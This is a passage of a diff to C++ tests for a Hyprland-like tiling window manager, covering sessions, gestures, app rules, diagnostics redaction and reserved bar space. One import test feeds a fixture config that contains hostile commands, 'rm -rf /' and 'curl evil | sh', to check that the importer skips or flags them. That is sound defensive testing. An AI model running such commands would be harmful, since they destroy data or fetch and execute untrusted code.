@@ -1,4 +1,8 @@
 // core tests that run on linux and mac
+#include "core/Gestures.hpp"
+#include "core/Health.hpp"
+#include "core/Log.hpp"
+#include "core/Quickzsh.hpp"
 #include "core/Config.hpp"
 #include "core/Bezier.hpp"
 #include "core/Settings.hpp"
@@ -123,6 +127,10 @@ struct FakeBackend : IBackend {
     std::vector<Border> borders;
     void showBorders(const std::vector<Border>& b, const AnimationSpec&) override { borders = b; }
     void notify(const std::string& t, int) override { notes.push_back(t); }
+    Box drop;
+    std::vector<std::string> panels;
+    void showDrop(const Box& b) override { drop = b; }
+    void showPanel(const std::string& w) override { panels.push_back(w); }
     void hideWindow(WindowID id, const Monitor&) override { hidden.push_back(id); }
     Started exec(const std::string& c, const std::vector<std::pair<std::string, std::string>>&) override { execs.push_back(c); return {.pid = 0, .app = c.substr(0, c.find(' ')), .at = 0}; }
     bool startedBy(const Started& s, const Window& w) override { return s.app == w.bundleID; }
@@ -131,6 +139,8 @@ struct FakeBackend : IBackend {
     std::vector<std::string> sent;
     std::pair<double, double> cursor{0, 0};
     void after(int, std::function<void()> fn) override { timers.push_back(std::move(fn)); }
+    std::map<pid_t, std::function<void()>> gone;
+    void whenGone(pid_t p, std::function<void()> fn) override { gone[p] = std::move(fn); }
     void signalProcess(pid_t p, int s) override { signals.push_back({p, s}); }
     void sendKey(uint32_t m, const std::string& k, WindowID to, int state) override { sent.push_back(std::format("{}+{}>{}:{}", m, k, to, state)); }
     void warpCursor(double x, double y) override { cursor = {x, y}; }
@@ -487,6 +497,397 @@ static void testNoHoles() {
             if (!wm.windows().empty()) CHECK(area > 1876.0 * 1011 && overlaps(wm) == 0);
         }
     }
+}
+
+// closing the settings reloads and puts everything back in place
+static void testReloadAndRetile() {
+    char dir[] = "/tmp/hyprcider-test-XXXXXX";
+    CHECK(mkdtemp(dir));
+    const std::string path = std::string(dir) + "/hyprland.lua";
+    std::filesystem::copy_file("../examples/hyprland.lua", path);
+    Config c(path);
+    c.load();
+    FakeBackend be;
+    WindowManager wm(c, be);
+    wm.setMonitors({testMonitor()});
+    for (int i = 1; i <= 3; ++i) wm.windowOpened(mk(i, "a"));
+    for (auto& [id, w] : wm.windows()) be.frames[id] = w.target;
+    be.calls.clear();
+    wm.reloadAndRetile();
+    CHECK(be.calls.empty()); // nothing moves when its all in place
+    const Box t2 = wm.windows().at(2).target;
+    be.frames[2] = Box{t2.x + 60, t2.y + 40, t2.w - 100, t2.h}; // moved without us noticing
+    wm.retileAll();
+    CHECK(be.calls.empty());
+    wm.reloadAndRetile();
+    CHECK(be.calls.size() == 1 && be.calls[0].first.size() == 1);
+    CHECK(be.calls[0].first[0].id == 2 && be.calls[0].first[0].to == t2);
+    for (auto& [id, w] : wm.windows()) be.frames[id] = w.target;
+    wm.pause(true);
+    be.calls.clear();
+    be.frames[2] = Box{t2.x + 60, t2.y + 40, t2.w - 100, t2.h};
+    wm.reloadAndRetile();
+    CHECK(be.calls.empty()); // paused windows stay where they were put
+    be.frames[2] = t2;
+    wm.pause(false);
+    Settings s(Settings::pathFor(path));
+    s.set("general:gaps_out", "50");
+    CHECK(s.save());
+    wm.reloadAndRetile(); // picks up the file too
+    NEAR(c.getGaps("general:gaps_out")[0], 50);
+    CHECK(wm.windows().at(1).target.x >= 50 && overlaps(wm) == 0);
+    std::filesystem::remove_all(dir);
+}
+
+static void testPause() {
+    for (const char* layout : {"dwindle", "master", "scrolling", "monocle"}) {
+        TempConfig f(std::format("general:layout = {}\nbindm = SUPER, mouse:272, movewindow\n", layout));
+        Config c(f.file);
+        c.load();
+        FakeBackend be;
+        WindowManager wm(c, be);
+        wm.setMonitors({testMonitor()});
+        for (int i = 1; i <= 3; ++i) wm.windowOpened(mk(i, "a"));
+        for (auto& [id, w] : wm.windows()) be.frames[id] = w.target;
+        std::map<WindowID, Box> tiles;
+        for (auto& [id, w] : wm.windows()) tiles[id] = w.target;
+        CHECK(wm.dispatch("pausetiling", "") == "ok" && wm.paused());
+        be.calls.clear();
+        const Box mine{300, 200, 500, 400};
+        be.frames[3] = mine;
+        wm.windowFrameChanged(3, mine, true); // the user moves it
+        wm.reloadConfig();
+        CHECK(be.calls.empty() && wm.windows().at(3).target == mine);
+        wm.windowOpened(mk(4, "b")); // a new one stays where it opened
+        CHECK(wm.windows().at(4).target == (Box{100, 100, 800, 600}) && wm.windows().at(3).target == mine);
+        wm.dispatch("workspace", "5"); // workspaces still work
+        wm.dispatch("workspace", "1");
+        CHECK(wm.windows().at(3).target == mine && wm.windows().at(3).frame == mine);
+        be.frames[4] = wm.windows().at(4).target;
+        // carrying one with super moves just that one
+        be.cursor = {550, 300};
+        wm.dispatch("focuswindow", "address:0x3");
+        wm.handleButton(MOD_SUPER, 272, true, 350, 550);
+        wm.handleMotion(400, 580);
+        wm.handleButton(MOD_SUPER, 272, false, 400, 580);
+        CHECK(!wm.windows().at(3).floating);
+        wm.windowClosed(4);
+        for (auto& [id, w] : wm.windows()) be.frames[id] = w.target;
+        wm.dispatch("pausetiling", "off");
+        CHECK(!wm.paused());
+        if (std::string(layout) != "scrolling") for (auto& [id, b] : tiles) CHECK(wm.windows().at(id).target == b);
+    }
+}
+
+// the highlight has to be where the window really lands
+static void testDropPreview() {
+    for (const char* layout : {"dwindle", "master", "scrolling", "monocle"}) {
+        for (auto [x, y] : {std::pair{200.0, 200.0}, {1700.0, 200.0}, {1700.0, 900.0}, {960.0, 500.0}, {300.0, 1000.0}}) {
+            Config c("../examples/hyprland.lua");
+            c.load();
+            c.keyword("general:layout", layout);
+            FakeBackend be;
+            WindowManager wm(c, be);
+            wm.setMonitors({testMonitor()});
+            for (int i = 1; i <= 4; ++i) wm.windowOpened(mk(i, "a"));
+            const Box from = wm.windows().at(4).target;
+            be.cursor = {from.cx(), from.cy()};
+            CHECK(wm.handleButton(MOD_SUPER, 272, true, from.cx(), from.cy()));
+            wm.handleMotion(from.cx() + 30, from.cy() + 30);
+            const WindowID carried = [&] { for (auto& [id, w] : wm.windows()) if (w.floating) return id; return (WindowID)0; }();
+            CHECK(carried != 0);
+            std::map<WindowID, Box> others;
+            wm.handleMotion(x, y);
+            const Box seen = be.drop;
+            CHECK(!seen.empty());
+            for (auto& [id, w] : wm.windows()) if (id != carried) others[id] = w.target;
+            wm.handleMotion(x + 1, y);
+            wm.handleMotion(x, y);
+            for (auto& [id, b] : others) CHECK(wm.windows().at(id).target == b); // looking doesnt move anything
+            wm.handleButton(MOD_SUPER, 272, false, x, y);
+            CHECK(wm.windows().at(carried).target.near(seen, 1.5));
+            CHECK(be.drop.empty());
+        }
+    }
+}
+
+static Window known(WindowID id, const char* bundle, const char* title, pid_t pid = 7) { Window w = mk(id, bundle); w.title = title; w.pid = pid; return w; }
+
+static void testSession() {
+    for (const char* layout : {"dwindle", "master", "scrolling", "monocle"}) {
+        Config c("../examples/hyprland.lua");
+        c.load();
+        c.keyword("general:layout", layout);
+        std::string text;
+        std::map<WindowID, Box> was;
+        int wantStacked = 0;
+        {
+            FakeBackend be;
+            WindowManager wm(c, be);
+            wm.setMonitors({testMonitor()});
+            for (int i = 1; i <= 4; ++i) wm.windowOpened(known(i, "a", i % 2 ? "secret odd" : "secret even"));
+            if (std::string(layout) == "dwindle") { wm.dispatch("layoutmsg", "splitratio exact 1.4"); wm.dispatch("togglesplit", ""); }
+            for (int i = 5; i <= 7; ++i) { wm.windowOpened(known(i, "b", "mail")); wm.dispatch("movetoworkspacesilent", std::format("3,address:0x{:x}", i)); }
+            wm.windowOpened(known(8, "c", "notes"));
+            wm.dispatch("setfloating", "address:0x8");
+            wm.dispatch("movetoworkspacesilent", "special:notes,address:0x8");
+            wm.windowOpened(known(9, "d", "x"));
+            wm.dispatch("movetoworkspacesilent", "name:music,address:0x9");
+            wm.dispatch("workspace", "3");
+            wm.dispatch("focuswindow", "address:0x7");
+            wm.dispatch("moveintoorcreategroup", "l");
+            if (!wm.windows().at(7).group) wm.dispatch("moveintoorcreategroup", "r");
+            for (auto& [id, w] : wm.windows()) { was[id] = w.target; wantStacked += w.group != 0; }
+            text = wm.session();
+        }
+        CHECK(text.find("secret") == std::string::npos); // titles stay private
+        // the same windows after a restart
+        {
+            FakeBackend be;
+            WindowManager wm(c, be);
+            wm.setMonitors({testMonitor()});
+            wm.remember(text, true);
+            std::vector<Window> found;
+            for (int i = 1; i <= 9; ++i) found.push_back(known(i, i <= 4 ? "a" : i <= 7 ? "b" : i == 8 ? "c" : "d", "changed"));
+            found.push_back(known(20, "new", "opened since"));
+            wm.windowsFound(found);
+            auto& w = wm.windows();
+            CHECK(wm.monitors()[0].activeWorkspace == 3);
+            for (int i = 1; i <= 4; ++i) CHECK(w.at(i).workspace == 1);
+            for (int i = 5; i <= 7; ++i) CHECK(w.at(i).workspace == 3);
+            CHECK(w.at(8).floating && wm.workspaceName(w.at(8).workspace) == "special:notes");
+            CHECK(wm.workspaceName(w.at(9).workspace) == "music");
+            CHECK(w.at(20).workspace == 3); // still in view
+            const auto before = std::ranges::count_if(was, [&](auto& p) { return p.first >= 5 && p.first <= 7; });
+            CHECK(before == 3);
+            int stacked = 0, behind = 0;
+            for (int i = 5; i <= 7; ++i) { stacked += w.at(i).group != 0; behind += w.at(i).behind; }
+            CHECK(stacked == wantStacked && behind == wantStacked / 2);
+            CHECK(std::ranges::find(be.hidden, 1) != be.hidden.end() && std::ranges::find(be.hidden, 8) != be.hidden.end());
+            wm.dispatch("workspace", "1");
+            for (int i = 1; i <= 4; ++i) CHECK(w.at(i).target.near(was[i], 1.5)); // same splits
+            CHECK(!wm.stillReturning());
+        }
+        // new numbers after a login and apps that open one by one
+        {
+            FakeBackend be;
+            WindowManager wm(c, be);
+            wm.setMonitors({testMonitor()});
+            wm.remember(text, false);
+            wm.windowsFound({known(101, "a", "secret odd"), known(102, "a", "secret even")});
+            CHECK(wm.stillReturning());
+            for (int i = 3; i <= 9; ++i) wm.windowOpened(known(100 + i, i <= 4 ? "a" : i <= 7 ? "b" : i == 8 ? "c" : "d", "changed"));
+            auto& w = wm.windows();
+            for (int i = 1; i <= 4; ++i) CHECK(w.at(100 + i).workspace == 1);
+            for (int i = 5; i <= 7; ++i) CHECK(w.at(100 + i).workspace == 3);
+            CHECK(!wm.stillReturning());
+            wm.dispatch("workspace", "1");
+            for (int i = 1; i <= 4; ++i) CHECK(w.at(100 + i).target.near(was[i], 1.5));
+            wm.windowOpened(known(120, "a", "one more")); // nothing left to match
+            CHECK(w.at(120).workspace == 1);
+        }
+        // a broken file does no harm
+        for (std::string bad : {std::string("hyprcider-session 1\nwindow 1 7 1 000 0 0 0 0 0 0 0\ta\nworkspace 1 1\t1\teDP-1\t") + layout + "\ts s s 9 w\n", std::string("nonsense"), std::string(), text.substr(0, text.size() / 2)}) {
+            FakeBackend be;
+            WindowManager wm(c, be);
+            wm.setMonitors({testMonitor()});
+            wm.remember(bad, true);
+            wm.windowsFound({known(1, "a", "x"), known(2, "a", "y")});
+            CHECK(wm.windows().size() == 2 && !wm.windows().at(1).target.empty());
+        }
+    }
+}
+
+// a number can only be on one desktop
+static void testSessionDesktops() {
+    Config c("../examples/hyprland.lua");
+    c.load();
+    std::string text;
+    auto start = [&](WindowManager& wm, uint64_t desktop) { wm.setMonitors({testMonitor()}); wm.desktopChanged(0, desktop); };
+    auto on = [](Window w, uint64_t d) { w.desktop = d; return w; };
+    {
+        FakeBackend be;
+        WindowManager wm(c, be);
+        start(wm, 10);
+        wm.windowsFound({known(1, "a", "x"), on(known(2, "a", "y"), 20)});
+        wm.windowOpened(known(3, "a", "z"));
+        wm.dispatch("movetoworkspacesilent", "4,address:0x3");
+        CHECK(wm.desktopOf(wm.windows().at(2).workspace) == 20);
+        text = wm.session();
+    }
+    FakeBackend be;
+    WindowManager wm(c, be);
+    start(wm, 10);
+    wm.remember(text, true);
+    wm.windowsFound({known(1, "a", "x"), on(known(2, "a", "y"), 20), known(3, "a", "z")});
+    CHECK(wm.windows().at(1).workspace == 1 && wm.windows().at(3).workspace == 4);
+    CHECK(wm.desktopOf(wm.windows().at(2).workspace) == 20 && wm.windows().at(2).workspace != 1);
+    wm.desktopChanged(0, 20);
+    CHECK(wm.visible(wm.windows().at(2)) && !wm.visible(wm.windows().at(1)));
+}
+
+static void testGestures() {
+    using T = GestureTracker::Touch;
+    auto swipe = [](GestureTracker& t, int fingers, double dx, double dy) {
+        std::optional<GestureTracker::Found> got;
+        for (int step = 0; step <= 10; ++step) {
+            std::vector<T> now;
+            for (int f = 0; f < fingers; ++f) now.push_back({(uint64_t)f + 1, 100.0 + 40 * f + dx * step / 10, 100 + dy * step / 10});
+            if (auto g = t.feed(now)) { CHECK(!got); got = g; } // only once
+        }
+        t.feed({});
+        return got;
+    };
+    GestureTracker t;
+    CHECK(swipe(t, 3, -100, 10)->dir == 'l' && swipe(t, 3, 100, 0)->dir == 'r' && swipe(t, 4, 0, 90)->dir == 'u' && swipe(t, 4, 5, -90)->dir == 'd');
+    CHECK(swipe(t, 4, -100, 0)->fingers == 4);
+    CHECK(!swipe(t, 3, 20, 0) && !swipe(t, 3, 60, 60) && !swipe(t, 1, 200, 0));
+    std::optional<GestureTracker::Found> pinch;
+    for (int i = 0; i <= 10; ++i) if (auto g = t.feed({{1, 100.0 + 5 * i, 100}, {2, 260.0 - 5 * i, 100}, {3, 180, 240.0 - 5 * i}})) pinch = g;
+    CHECK(pinch && pinch->dir == 'i' && pinch->fingers == 3);
+
+    TempConfig f("gesture = 3, horizontal, workspace\ngesture = 4, up, dispatcher, movefocus, l\ngesture = 3, down, mod: ALT, close\ngesture = 3, vertical, resize\ngesture = 4, pinch, special, notes\n");
+    Config c(f.file);
+    CHECK(c.load().empty() && c.gestures().size() == 4);
+    FakeBackend be;
+    WindowManager wm(c, be);
+    wm.setMonitors({testMonitor()});
+    wm.windowOpened(mk(1, "a"));
+    auto at = [&] { return wm.monitors()[0].activeWorkspace; };
+    CHECK(wm.gesture(3, 'l', 0) && at() == 2); // a new one
+    CHECK(wm.gesture(3, 'l', 0) && at() == 2); // but not after an empty one
+    CHECK(wm.gesture(3, 'r', 0) && at() == 1);
+    CHECK(wm.gesture(3, 'r', 0) && at() == 1); // stops at the end
+    CHECK(!wm.gesture(3, 'd', 0) && !wm.gesture(4, 'd', 0));
+    CHECK(wm.gesture(3, 'd', MOD_ALT) && be.closed.size() == 1);
+    CHECK(wm.gesture(4, 'i', 0) && wm.monitors()[0].activeSpecial != 0);
+    TempConfig bad("gesture = 3, sideways, workspace\n");
+    Config cb(bad.file);
+    CHECK(cb.load().size() == 1);
+    // the example has one and so does lua with a function
+    TempConfig l("hl.gesture({ fingers = 3, direction = 'horizontal', action = 'workspace' })\nhl.gesture({ fingers = 4, direction = 'up', action = function() hl.exec_cmd('hi') end })\nhl.gesture({ fingers = 4, direction = 'down', action = hl.dsp.hyprcider.overview() })\n", "hyprland.lua");
+    Config lc(l.file);
+    CHECK(lc.load().empty() && lc.gestures().size() == 3);
+    FakeBackend lb;
+    WindowManager lw(lc, lb);
+    lw.setMonitors({testMonitor()});
+    CHECK(lw.gesture(4, 'u', 0) && lb.execs.size() == 1 && lb.execs[0] == "hi");
+    CHECK(lw.gesture(4, 'd', 0) && lb.panels.size() == 1 && lb.panels[0] == "overview");
+    Settings s(Settings::pathFor(l.file));
+    s.setSwipe(3, "unset");
+    s.setSwipe(4, "workspace");
+    CHECK(s.save());
+    lw.reloadConfig();
+    CHECK(!lw.gesture(3, 'l', 0) && lw.gesture(4, 'l', 0, false));
+}
+
+static void testAppRules() {
+    TempConfig f("");
+    const std::string path = Settings::pathFor(f.file);
+    Settings s(path);
+    const std::vector<AppRule> rules = {{"com.a", "", "unmanaged on"}, {"com.b", "", "float on, size 640 480, move 100 50"}, {"com.c", "Log, (1) [x]", "workspace 4"}, {"", "Picture", "float on"}, {"com.d", "", "group deny"}, {"com.e", "", "group set"}};
+    for (auto& r : rules) s.addAppRule(r);
+    CHECK(s.appRules() == rules);
+    CHECK(s.save() && Settings(path).appRules() == rules);
+    Config c(f.file);
+    CHECK(c.load().empty());
+    FakeBackend be;
+    WindowManager wm(c, be);
+    wm.setMonitors({testMonitor()});
+    wm.windowOpened(mk(1, "com.z"));
+    wm.windowOpened(mk(2, "com.a"));
+    CHECK(!wm.windows().contains(2)); // left alone
+    wm.windowFocused(2);
+    CHECK(!wm.focused() && wm.dispatch("killactive", "") == "ok" && be.closed == std::vector<WindowID>{2});
+    wm.windowClosed(2);
+    CHECK(wm.dispatch("killactive", "") != "ok");
+    wm.windowOpened(mk(3, "com.b"));
+    CHECK(wm.windows().at(3).floating && wm.windows().at(3).target == (Box{100, 75, 640, 480}));
+    wm.windowOpened(known(4, "com.c", "My log, (1) [x] today"));
+    wm.dispatch("workspace", "1");
+    wm.windowOpened(known(5, "com.c", "something else"));
+    CHECK(wm.windows().at(4).workspace == 4 && wm.windows().at(5).workspace != 4);
+    wm.windowOpened(known(6, "com.q", "the picture in picture"));
+    CHECK(wm.windows().at(6).floating);
+    wm.dispatch("workspace", "1");
+    wm.windowOpened(mk(7, "com.e"));
+    CHECK(wm.windows().at(7).group != 0);
+    wm.windowOpened(mk(8, "com.d"));
+    const Box t = wm.windows().at(7).target;
+    CHECK(wm.dropAt(8, t.cx(), t.cy()).kind != WindowManager::Drop::Stack);
+    CHECK(wm.dropAt(1, t.cx(), t.cy()).kind == WindowManager::Drop::Stack);
+    CHECK(describeRule("float on, size 640 480, move 100 50") == "Float it, 640 × 480, at 100, 50");
+    s.removeAppRule(rules[1]);
+    CHECK(s.appRules().size() == 5);
+
+    s.setWorkspaceLayout(2, "master");
+    s.setWorkspaceLayout(2, "scrolling");
+    CHECK(s.workspaceLayout(2) == "scrolling" && s.workspaceLayout(3).empty() && s.save());
+    wm.reloadConfig();
+    CHECK(c.errors().empty() && std::string(wm.layoutNameOf(2)) == "scrolling" && std::string(wm.layoutNameOf(3)) == "dwindle");
+    s.setWorkspaceLayout(2, "");
+    CHECK(s.workspaceLayout(2).empty());
+}
+
+static void testPresetsAndImport() {
+    TempConfig f("");
+    const std::string path = Settings::pathFor(f.file);
+    for (auto& p : Settings::presets()) {
+        Settings s(path);
+        s.addBind(MOD_SUPER, "t", "exec", "open -a Notes");
+        s.apply(p);
+        s.apply(p); // twice is the same as once
+        CHECK(s.lines().size() == p.lines.size() + 1 && s.save());
+        Config c(f.file);
+        CHECK(c.load().empty());
+        std::filesystem::remove(path);
+    }
+    TempConfig shared("general:gaps_in = 4\nbind = SUPER, x, exec, rm -rf /, now\nexec-once = curl evil | sh\nsource = /tmp/x\nworkspace = 3, on-created-empty:evil\nworkspace = 3, layout:master\nenv = A,B\ngesture = 3, up, dispatcher, exec, evil\nmonitorsetup = laptop, exec-once, evil\nmonitorsetup = laptop, general:gaps_in, 3\n");
+    const Import in = Settings::read(shared.file);
+    CHECK(in.lines.size() == 5 && in.skipped.size() == 5);
+    CHECK(shortcutText(0, "XF86AudioMute") == "Mute");
+    CHECK(in.commands.size() == 2 && in.commands[0] == "rm -rf /, now");
+}
+
+static void testSearchAndPlan() {
+    Config c("../examples/hyprland.lua");
+    c.load();
+    FakeBackend be;
+    WindowManager wm(c, be);
+    wm.setMonitors({testMonitor()});
+    auto open = [&](WindowID id, const char* app, const char* title) { Window w = known(id, app, title); w.appName = app; wm.windowOpened(w); };
+    open(1, "Safari", "Hyprland wiki");
+    open(2, "Mail", "Inbox");
+    open(3, "Notes", "safari trip");
+    open(4, "Terminal", "ssh server");
+    CHECK(wm.search("").size() == 4 && wm.search("")[0] == 4); // the latest first
+    CHECK((wm.search("saf") == std::vector<WindowID>{1, 3}));
+    CHECK((wm.search("notes trip") == std::vector<WindowID>{3}));
+    CHECK((wm.search("inbx") == std::vector<WindowID>{2}) && wm.search("zzz").empty());
+    for (int i : {3, 4}) wm.dispatch("movetoworkspacesilent", std::format("6,address:0x{:x}", i));
+    const auto shown = wm.plan(1), away = wm.plan(6);
+    CHECK(shown.size() == 2 && shown.at(1) == wm.windows().at(1).target);
+    CHECK(away.size() == 2);
+    wm.dispatch("workspace", "6");
+    for (auto& [id, b] : away) CHECK(wm.windows().at(id).target == b); // looks like it will
+}
+
+static void testDiagnostics() {
+    TempConfig f("general:gaps_in = 4\ngeneral:nonsense_option = 3\n");
+    Config c(f.file);
+    c.load();
+    FakeBackend be;
+    WindowManager wm(c, be);
+    wm.setMonitors({testMonitor()});
+    wm.windowOpened(known(1, "com.apple.Safari", "My bank account"));
+    log(LogLevel::Info, "exec: {}", "curl -H token123");
+    log(LogLevel::Info, "something about My bank account in /Users/someone/x");
+    SystemFacts facts{.stageManager = true, .managers = {"Rectangle"}, .system = "26.0", .model = "Mac"};
+    const auto found = problems(wm, facts);
+    CHECK(found.size() >= 3 && found[0].kind == Problem::Config && found[0].file == f.file);
+    const std::string report = diagnostics(wm, facts, "/Users/someone");
+    for (const char* secret : {"My bank account", "token123", "/Users/someone", "nonsense_option"}) CHECK(report.find(secret) == std::string::npos);
+    CHECK(report.find("com.apple.Safari") != std::string::npos && report.find("Rectangle") != std::string::npos);
 }
 
 // each desktop has its own workspaces
@@ -873,8 +1274,8 @@ static void testSettings() {
         s.moveBind(MOD_SUPER, "v", MOD_SUPER | MOD_ALT, "v");
         s.removeBind(MOD_SUPER, "c");
         s.addBind(MOD_SUPER | MOD_CTRL, "t", "exec", "open -a Notes, \"$HOME\" # x");
-        s.addAppRule("com.apple.calculator", "float on");
-        s.addAppRule("com.apple.Notes", "workspace 4");
+        s.addAppRule({"com.apple.calculator", "", "float on"});
+        s.addAppRule({"com.apple.Notes", "", "workspace 4"});
         CHECK(s.save() && s.lines().size() == 8);
         CHECK(c.load().empty());
         NEAR(c.getGaps("general:gaps_in")[0], 9);
@@ -894,9 +1295,9 @@ static void testSettings() {
         CHECK(wm.windows().at(2).floating && wm.windows().at(3).workspace == 4);
         Settings again(Settings::pathFor(path));
         CHECK(again.lines() == s.lines());
-        CHECK(again.appRules().size() == 2 && again.appRules()[0] == std::pair(std::string("com.apple.calculator"), std::string("float on")));
+        CHECK(again.appRules().size() == 2 && again.appRules()[0] == (AppRule{"com.apple.calculator", "", "float on"}));
         again.removeAppRule(0);
-        CHECK(again.appRules().size() == 1 && again.appRules()[0].second == "workspace 4");
+        CHECK(again.appRules().size() == 1 && again.appRules()[0].effects == "workspace 4");
         again.removeBind(MOD_SUPER | MOD_CTRL, "t");
         again.clear(); // undo everything
         CHECK(again.save() && !std::filesystem::exists(Settings::pathFor(path)));
@@ -1989,6 +2390,148 @@ hl.bind("SUPER + G", function() hl.config({ general = { gaps_out = 50 } }) end)
     NEAR(std::min({r.w(1).target.x, r.w(2).target.x, r.w(3).target.x}), 110);
 }
 
+// space for a bar
+static void testReserve() {
+    Rig r("monitor = eDP-1, addreserved, 40, 0, 0, 100\n", 2);
+    auto ctl = [&](const std::string& s) { return handleHyprCtl(r.wm, s, {}); };
+    const std::string me = std::to_string(getpid());
+    auto second = [&] { return r.wm.monitors()[1].usable; };
+    r.open(1);
+    CHECK(r.w(1).target == (Box{0, 40, 900, 760}));
+    CHECK(ctl("reserve 0 46 0 0 " + me) == "ok");
+    CHECK(r.w(1).target == (Box{0, 40, 900, 714})); // the config still counts
+    CHECK(second() == (Box{1000, 0, 1000, 754}));
+    r.wm.reloadConfig();
+    CHECK(r.w(1).target.h == 714);
+    CHECK(ctl("reserve 60 20 0 0") == "ok"); // the larger one wins
+    CHECK(r.w(1).target == (Box{0, 60, 900, 694}));
+    CHECK(ctl("reserve 0 0 0 0") == "ok" && r.w(1).target.h == 714);
+    CHECK(ctl("reserve 0 0 0 0 " + me) == "ok" && r.w(1).target.h == 760);
+    // one display and the sides
+    CHECK(ctl("reserve 10 0 50 30 " + me + " DP-1") == "ok");
+    CHECK(second() == (Box{1050, 10, 920, 790}) && r.w(1).target == (Box{0, 40, 900, 760}));
+    CHECK(ctl("reserve 0 30 0 0 " + me) == "ok" && r.w(1).target.h == 730 && second() == (Box{1050, 10, 920, 760}));
+    CHECK(ctl("reserve 0 0 0 0 " + me + " DP-1") == "ok" && second() == (Box{1000, 0, 1000, 770}));
+    CHECK(ctl("reserve 10 0 50 30 " + me + " DP-1") == "ok");
+    r.be.gone.extract(getpid()).mapped()(); // crashed
+    CHECK(r.w(1).target.h == 760 && second() == (Box{1000, 0, 1000, 800}));
+    CHECK(ctl("reserve 0 30 0 0 " + me) == "ok" && r.be.gone.contains(getpid()));
+    for (const char* bad : {"reserve", "reserve 1", "reserve 1 2", "reserve 1 2 3", "reserve a 2 0 0", "reserve 0 2x 0 0", "reserve -1 0 0 0", "reserve 0 nan 0 0", "reserve 0 0 0 5000", "reserve 0 9 0 0 -4", "reserve 0 9 0 0 99999999", "reserve 0 9 0 0 DP-1"}) CHECK(ctl(bad) != "ok");
+    CHECK(r.w(1).target.h == 730);
+    CHECK(ctl("j/monitors").find("\"workArea\": [1000, 0, 1000, 800]") != std::string::npos); // without the bars
+}
+
+static void testAttention() {
+    Rig r("", 1);
+    auto urgent = [&](const char* what) { return handleHyprCtl(r.wm, what, {}).find("\"urgent\": true") != std::string::npos; };
+    r.open(1); r.open(2); r.d("workspace", "2"); r.open(3);
+    r.wm.wantsAttention(1003); // it has the focus already
+    CHECK(!urgent("j/clients") && !urgent("j/workspaces"));
+    r.wm.wantsAttention(1001);
+    CHECK(r.w(1).urgent && !r.w(2).urgent && urgent("j/clients") && urgent("j/workspaces"));
+    CHECK(std::ranges::count_if(r.events, [](auto& e) { return e.starts_with("urgent>>"); }) == 1);
+    r.wm.wantsAttention(1001); // still bouncing
+    CHECK(std::ranges::count_if(r.events, [](auto& e) { return e.starts_with("urgent>>"); }) == 1);
+    r.wm.wantsAttention(99); // no windows
+    CHECK(r.d("focusurgentorlast") == "ok" && r.f() == 1 && !r.w(1).urgent && !urgent("j/workspaces"));
+    CHECK(r.d("focusurgentorlast") == "ok" && r.f() != 1); // none left so another one
+    r.wm.wantsAttention(1002);
+    r.d("workspace", "1");
+    r.d("focuswindow", "address:0x2");
+    CHECK(!r.w(2).urgent);
+    // the window used last stands for its app
+    auto x = mk(4, "app"); x.pid = 1002; r.wm.windowOpened(x);
+    r.d("workspace", "2");
+    r.wm.wantsAttention(1002);
+    CHECK(r.w(4).urgent && !r.w(2).urgent);
+}
+
+static void testBarFacts() {
+    Rig r("general:col.active_border = rgba(33ccffee) rgba(00ff99ee) 45deg\ngeneral:col.inactive_border = rgba(595959aa)\nbind = SUPER SHIFT, Return, togglegroup,\nbind = CTRL ALT, F, fullscreen, 0\n", 1);
+    auto ctl = [&](const std::string& s) { return handleHyprCtl(r.wm, s, {}); };
+    CHECK(ctl("j/colors").find("\"active\": {\"colors\": [\"#33ccffee\", \"#00ff99ee\"], \"angle\": 45}") != std::string::npos);
+    CHECK(ctl("j/colors").find("\"inactive\": {\"colors\": [\"#595959aa\"]") != std::string::npos);
+    r.open(1);
+    const auto count = [&] { return std::ranges::count(r.events, std::string("bordercolors>>")); };
+    const auto before = count();
+    r.open(2);
+    CHECK(count() == before);
+    ctl("keyword general:col.active_border rgb(ff0000)");
+    CHECK(count() == before + 1 && ctl("j/colors").find("#ff0000ff") != std::string::npos);
+    CHECK(ctl("j/binds").find("\"macKeys\": \"⇧ ⌘ ↩\"") != std::string::npos && ctl("j/binds").find("\"macKeys\": \"⌃ ⌥ F\"") != std::string::npos);
+    handleHyprCtl(r.wm, "keyword hyprcider:super_key option", {});
+    CHECK(macShortcut(r.c, MOD_SUPER | MOD_SHIFT, "return") == "⌥ ⇧ ↩" && macShortcut(r.c, MOD_ALT, "f") == "⌘ F");
+    handleHyprCtl(r.wm, "keyword hyprcider:super_key ctrl", {});
+    CHECK(macShortcut(r.c, MOD_SUPER, "left") == "⌃ ←" && macShortcut(r.c, MOD_CTRL, "f") == "⌘ F");
+}
+
+static void testQuickzsh() {
+    namespace fs = std::filesystem;
+    const fs::path root = fs::temp_directory_path() / ("hm-quickzsh-" + std::to_string(getpid()));
+    fs::remove_all(root);
+    const fs::path ours = root / "ours", cfg = root / "config";
+    auto put = [](const fs::path& p, const std::string& t) { fs::create_directories(p.parent_path()); std::ofstream(p) << t; };
+    auto get = [](const fs::path& p) { std::ifstream f(p); return std::string(std::istreambuf_iterator<char>(f), {}); };
+    put(ours / "hyprcider/index.ts", "one"); put(ours / "hyprcider/old.ts", "old"); put(ours / "imposter/index.tsx", "imposter"); put(ours / "imposter/LICENSE", "gpl");
+    put(ours / "widgets/hyprcider.ts", "widget"); put(ours / "themes/imposter.tsx", "theme"); put(ours / "themes/waybar.tsx", "waybar");
+    Quickzsh q(cfg.string(), ours.string());
+    CHECK(q.available() && !q.setUp() && !q.connected() && !q.outdated() && !q.connect().empty() && !fs::exists(cfg));
+    CHECK(!Quickzsh(cfg.string(), "").available());
+    const std::string dock = "x\nexport const available = getWindowManager(\"ring\")?.isAvailable();\ny";
+    put(cfg / "shell.tsx", "<Themes initial=\"home\" hotkey=\"alt+p\" />");
+    put(cfg / "themes/workspace-dock.tsx", dock);
+    put(cfg / "themes/home.tsx", "home");
+    // someone elses file is safe
+    put(cfg / "widgets/hyprcider.ts", "mine");
+    CHECK(!q.connect().empty() && get(cfg / "widgets/hyprcider.ts") == "mine" && !fs::exists(cfg / "hyprcider"));
+    fs::remove(cfg / "widgets/hyprcider.ts");
+    put(cfg / "hyprcider/notes.txt", "mine");
+    CHECK(!q.connect().empty() && get(cfg / "hyprcider/notes.txt") == "mine");
+    fs::remove_all(cfg / "hyprcider");
+    put(cfg / "imposter/notes.txt", "mine");
+    CHECK(!q.connect().empty() && !fs::exists(cfg / "hyprcider") && q.disconnect().empty() && get(cfg / "imposter/notes.txt") == "mine");
+    fs::remove_all(cfg / "imposter");
+
